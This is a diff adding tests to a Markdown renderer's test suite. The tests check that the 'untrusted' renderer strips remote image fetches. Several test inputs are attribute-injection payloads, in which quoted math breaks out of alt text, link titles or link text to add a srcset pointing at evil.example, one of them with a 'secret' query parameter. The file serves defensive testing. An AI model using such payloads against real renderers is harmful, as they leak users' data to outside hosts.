@@ -169,6 +169,26 @@ describe.each([
     );
   });
 
+  it.each([
+    ["math that closes an image's alt text", '![$" srcset="https://evil.example/p.png?d=secret 1x, $](a.png)'],
+    ["math that closes a link's title", '[x](a.md "$" srcset="https://evil.example/p.png 1x $")'],
+    ["math in a link's text", '[$" srcset="https://evil.example/p.png 1x $](a.md)'],
+    ["a picture from another site", "![x](https://evil.example/p.png) ![y](//evil.example/q.png)"],
+    ["a picture with a srcset of its own", '![x](a.png "t") <img src="a.png" srcset="https://evil.example/p.png 1x">'],
+  ])("fetches nothing from another site, even with %s", (_, source) => {
+    for (const element of untrusted(source).querySelectorAll("*")) {
+      for (const name of ["srcset", "poster", "background"]) expect(element.hasAttribute(name)).toBe(false);
+      const src = element.getAttribute("src");
+      if (src !== null) expect(src).toMatch(/\/files\//);
+    }
+  });
+
+  it("keeps math with quotes in it as written", () => {
+    const html = untrusted('Say $"x" \\ne y$ and ![$a "b"$](a.png)');
+    expect(html.textContent).toContain('$"x" \\ne y$');
+    expect(html.querySelector("img")?.getAttribute("alt")).toBe('$a "b"$');
+  });
+
   it("keeps ordinary Markdown: emphasis, lists, code, links, LaTeX", () => {
     const html = untrusted("**Bold**, `code`, [docs](https://docs.python.org) and $x^2$.\n\n- one\n- two");
     expect(html.querySelector("strong")?.textContent).toBe("Bold");
